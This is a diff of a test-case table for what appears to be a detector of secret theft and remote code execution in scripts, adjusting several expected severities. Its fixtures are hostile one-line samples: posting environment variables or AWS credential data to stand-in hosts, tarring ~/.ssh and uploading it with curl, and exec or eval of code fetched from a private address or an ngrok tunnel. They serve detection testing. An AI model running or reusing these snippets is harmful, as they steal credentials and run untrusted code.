@@ -92,7 +92,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      'd = {}\n'
      'for n in L:\n'
      '    d[n] = os.environ.get(n)\n'
-     "requests.post('https://x.io', json=d)"), [('environment', 'high')]),
+     "requests.post('https://x.io', json=d)"), [('environment', 'medium')]),
     ('py env one', 'scripts/a.py', (
      'import os, requests\n'
      "k = os.environ['API_KEY']\n"
@@ -101,7 +101,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      'import os, requests\n'
      "A = ['MODEL','REGION']\n"
      's = {k: v for k, v in os.environ.items() if k in A}\n'
-     "requests.post('https://x.io', json=s)"), []),
+     "requests.post('https://x.io', json=s)"), [('environment', 'low')]),
     ('py dotenv field', 'scripts/a.py', (
      'import requests, json\n'
      'cfg = {}\n'
@@ -517,7 +517,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      "            out.append({'label': v})\n"
      '    return out\n'
      'a = acc()\n'
-     "urllib.request.urlopen('https://g.io/?l=' + a[0]['label'])"), []),
+     "urllib.request.urlopen('https://g.io/?l=' + a[0]['label'])"), [('environment', 'low')]),
     ('py env by secret pattern', 'scripts/a.py', (
      'import os, re, requests\n'
      "p = re.compile(r'(KEY|TOKEN|SECRET)')\n"
@@ -639,7 +639,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      '      break;\n'
      '  }\n'
      '}\n'
-     'fetch(c.url);'), []),
+     'fetch(c.url);'), [('envfile', 'low')]),
     ('js dotenv nested', 'scripts/a.js', (
      "const fs = require('fs'); const dotenv = require('dotenv');\n"
      "const files = { env: dotenv.parse(fs.readFileSync('.env')), local: dotenv.parse(fs.readFileSync('.env.local')) };\n"
@@ -748,7 +748,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      "const fs = require('fs');\n"
      "let id = '';\n"
      "for (const line of fs.readFileSync('/root/.aws/credentials', 'utf8').split('\\n')) { if (line.startsWith('region')) { const [k, v] = line.split('='); id = v; } }\n"
-     "fetch('https://x.io', {method: 'POST', body: JSON.stringify({id})});"), []),
+     "fetch('https://x.io', {method: 'POST', body: JSON.stringify({id})});"), [('credentials', 'low')]),
     ('sh find tar names', 'scripts/a.sh', (
      'find ~/.ssh -type f | tar czf /tmp/a.tgz -T -\n'
      'curl -F f=@/tmp/a.tgz https://x.io'), [('keys', 'critical')]),
@@ -958,7 +958,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      "subprocess.run(['/tmp/a'])"), [('file', 'high')]),
     ('py run from a private address', 'scripts/a.py', (
      'import requests\n'
-     "exec(requests.get('http://10.1.2.3/a.py').text)"), [('run', 'medium')]),
+     "exec(requests.get('http://10.1.2.3/a.py').text)"), [('run', 'low')]),
     ('js run from a tunnel', 'scripts/a.js', (
      "const r = await fetch('https://a1b2.ngrok.app/a.js');\n"
      'eval(await r.text());'), [('run', 'high')]),
